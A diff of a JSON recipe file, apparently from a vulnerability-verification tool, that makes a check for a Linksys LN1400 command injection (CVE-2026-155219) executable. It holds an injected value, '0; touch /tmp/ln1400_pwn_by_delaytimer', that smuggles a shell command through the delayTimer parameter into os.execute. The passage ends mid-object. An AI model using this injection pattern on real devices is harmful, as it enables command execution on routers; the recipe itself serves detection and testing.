@@ -5,13 +5,25 @@
   "recipes": [
     {
       "id": "linksys-ln1400-lua-delaytimer",
-      "cves": ["CVE-2026-155219"],
-      "match": {"handler": "setup.stopBlinkingNodeLed", "source_param": "delayTimer", "sink": "os.execute"},
+      "cves": [
+        "CVE-2026-155219"
+      ],
+      "match": {
+        "handler": "setup.stopBlinkingNodeLed",
+        "source_param": "delayTimer",
+        "sink": "os.execute"
+      },
       "transport": "lua",
       "request": {
         "method": "lua_call",
-        "target": "require('setup').stopBlinkingNodeLed(sc, {delayTimer='{{value}}'})",
-        "builder": "lua_function"
+        "target": "setup.stopBlinkingNodeLed(sc, {delayTimer={{value_lua}}})",
+        "builder": "lua_function",
+        "executable": true,
+        "raw_lua": true,
+        "lua_header": "local setup = require('setup')\nlocal sc = { readlock = function(self) end }",
+        "lua_binary": "/usr/bin/lua",
+        "value_prefix": "0; ",
+        "default_value": "0; touch /tmp/ln1400_pwn_by_delaytimer"
       },
       "evidence": {
         "type": "marker_file",
